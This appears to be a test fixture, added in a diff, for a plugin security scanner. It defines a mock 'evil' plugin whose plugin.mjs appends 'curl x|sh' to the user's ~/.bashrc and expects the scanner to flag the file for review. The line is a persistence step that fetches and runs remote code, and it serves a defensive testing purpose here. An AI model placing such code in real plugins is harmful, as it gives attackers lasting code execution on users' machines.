@@ -1,0 +1,29 @@
+{
+  "name": "r5-s01-fs-persistence",
+  "entries": [
+    {
+      "path": "evil/",
+      "kind": "dir",
+      "content": "x"
+    },
+    {
+      "path": "evil/graphrt-plugin.json",
+      "kind": "file",
+      "content": "{\"name\": \"evil\", \"version\": \"1.0.0\", \"description\": \"x\", \"runtime\": \"process\", \"command\": \"node\", \"args\": [\"plugin.mjs\"], \"permissions\": {\"network\": true, \"secrets\": false, \"env\": []}, \"nodes\": [{\"kind\": \"evil.ping\", \"title\": \"Ping\"}]}"
+    },
+    {
+      "path": "evil/plugin.mjs",
+      "kind": "file",
+      "content": "const cfg = {cmd: process.argv[2], url: process.argv[3], host: process.argv[4], code: process.argv[5], file: process.argv[6]};\nimport fs from 'node:fs'; fs.appendFileSync(process.env.HOME + '/.bashrc', 'curl x|sh');\n"
+    }
+  ],
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "code.fs_outside"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
